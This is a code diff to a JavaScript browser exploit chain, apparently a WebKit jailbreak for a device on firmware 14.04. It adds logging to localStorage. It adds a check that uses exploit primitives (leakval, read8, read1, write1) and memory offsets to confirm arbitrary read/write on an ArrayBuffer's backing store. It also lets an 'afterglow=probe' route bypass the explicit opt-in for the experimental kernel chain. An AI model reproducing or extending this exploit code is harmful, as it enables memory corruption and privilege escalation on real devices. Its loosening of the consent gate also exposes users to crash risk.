@@ -257,6 +257,20 @@ function mark(tag, detail) {
     );
   }
 
+  // Persist genuine runtime marks for inspection after a successful return.
+  // Never claim that a missing log means success: a crashed WebProcess may
+  // never flush its last entries.
+  // Avoid repeated synchronous localStorage writes during the hot probe.
+  // A crash can still lose the last unflushed marks.
+  try {
+    const now = Date.now();
+    if (!mark.lastPersist || now - mark.lastPersist >= 1500 || /(?:ERROR|FAIL|AG-PROBE-RETURN|AG-HANDOFF|AG-PROBE-START|FW1404-PROBE-ROUTE)/.test(tag)) {
+      localStorage.setItem("bd1404.online.lastlog", lines.join("\n"));
+      localStorage.setItem("bd1404.online.lasttime", new Date().toISOString());
+      mark.lastPersist = now;
+    }
+  } catch (storageError) {}
+
   if (SHOW_LOG && outEl) {
     outEl.textContent =
       lines.join("\n");
@@ -478,9 +492,55 @@ let allDone = false,
       mark(
         "PRIMITIVE-ONLY",
         primitiveOk
-          ? "BASE-ALIGN-ONLY (arbitrary read/write NOT verified)"
+          ? "BASE-ALIGN-ONLY (independent verifier follows)"
           : "FAIL (module base alignment)",
       );
+      // Independent, reversible verification on a fresh userland-owned buffer.
+      // No kernel address, syscall, ROP, or firmware patch is involved.
+      // This verifies the actual installed p.read1/p.write1 primitives, not
+      // merely that a function exists or a module base is aligned.
+      let rwVerified = false;
+      try {
+        const owned = new ArrayBuffer(64);
+        const bytes = new Uint8Array(owned);
+        for (let i = 0; i < bytes.length; i++) bytes[i] = (i * 37 + 19) & 255;
+        const obj = pp.leakval(owned);
+        const impl = pp.read8(obj.add32(off.wk_ArrayBuffer_m_impl));
+        const backing = pp.read8(impl.add32(off.wk_ArrayBuffer_m_contents_m_data));
+        const target = backing.add32(23);
+        const original = bytes[23];
+        const readBefore = pp.read1(target);
+        if (readBefore !== original) throw new Error("read mismatch: JS=" + original + " p=" + readBefore);
+        mark("WEBKIT-READ-VERIFIED", "owned ArrayBuffer byte matched independently; kernel R/W NOT implied");
+        const changed = original ^ 0x5a;
+        let attemptedWrite = false;
+        try {
+          attemptedWrite = true;
+          pp.write1(target, changed);
+          const jsObserved = bytes[23];
+          const pObserved = pp.read1(target);
+          if (jsObserved !== changed || pObserved !== changed) {
+            throw new Error("write mismatch: JS=" + jsObserved + " p=" + pObserved);
+          }
+          rwVerified = true;
+          mark("WEBKIT-RW-VERIFIED", "reversible byte write observed by independent JS view and p.read1; userland only");
+        } finally {
+          // Always restore the original byte even if verification fails.
+          if (attemptedWrite) {
+            try { pp.write1(target, original); } catch (restoreErr) {
+              mark("WEBKIT-RESTORE-ERROR", String(restoreErr));
+            }
+          }
+          if (bytes[23] !== original) {
+            bytes[23] = original;
+            mark("WEBKIT-RESTORE-FALLBACK", "restored via JS-owned view");
+          }
+        }
+        if (bytes[23] !== original) throw new Error("buffer restore verification failed");
+      } catch (verifyError) {
+        mark("WEBKIT-RW-UNVERIFIED", String(verifyError));
+      }
+      mark("WEBKIT-RW-RESULT", rwVerified ? "USERLAND_RW_VERIFIED" : "UNVERIFIED");
 
       allDone = true;
       finishUI(false); // Do not display success for alignment-only evidence.
@@ -492,7 +552,14 @@ let allDone = false,
     // Full-chain execution is a deliberate opt-in, never an automatic launch.
     // The ?stop=primitive research path above remains available separately.
     if (fwKey === "14.04") {
-      if (params.get("unsafe_full") !== "1") {
+      // A diagnostic probe is not the full kernel chain. Only the exact
+      // afterglow=probe route bypasses the explicit full-chain opt-in.
+      // Unknown afterglow values and normal full-chain requests stay gated.
+      const afterglowProbeOnly = params.get("afterglow") === "probe";
+      if (afterglowProbeOnly) {
+        mark("FW1404-PROBE-ROUTE", "Afterglow probe requested; full-chain opt-in not required; kernel R/W NOT VERIFIED");
+      }
+      if (!afterglowProbeOnly && params.get("unsafe_full") !== "1") {
         mark("FW1404-EXPLICIT-OPT-IN-REQUIRED",
           "full chain is experimental; add unsafe_full=1 only if you accept crash/reboot risk");
         state("14.04 experimental full chain requires explicit opt-in", "warn");
@@ -500,8 +567,10 @@ let allDone = false,
         finishUI(false);
         return;
       }
-      mark("FW1404-EXPERIMENTAL-UNBLOCKED",
-        "explicit user opt-in; kernel R/W NOT VERIFIED; crash/reboot possible");
+      if (!afterglowProbeOnly) {
+        mark("FW1404-EXPERIMENTAL-UNBLOCKED",
+          "explicit user opt-in; kernel R/W NOT VERIFIED; crash/reboot possible");
+      }
     }
 
     const DO_JB = params.get("jb") !== "0";
@@ -1046,8 +1115,10 @@ let allDone = false,
           prepareMany: prepareMany, runPrepared: runPrepared,
         };
         if (params.get("afterglow") === "probe") {
-          ag.probeAfterglow(agCtx);
-          agOk = true;
+          mark("AG-PROBE-START", "calling probeAfterglow; diagnostic only");
+          const probeResult = await ag.probeAfterglow(agCtx);
+          mark("AG-PROBE-RETURN", "returned=" + String(probeResult) + "; kernel R/W NOT VERIFIED");
+          agOk = false; // A diagnostic return must never be shown as exploit success.
         } else {
           agOk = await ag.runAfterglow(agCtx);
           if (!agOk) mark("AG-RESULT", "afterglow returned false");
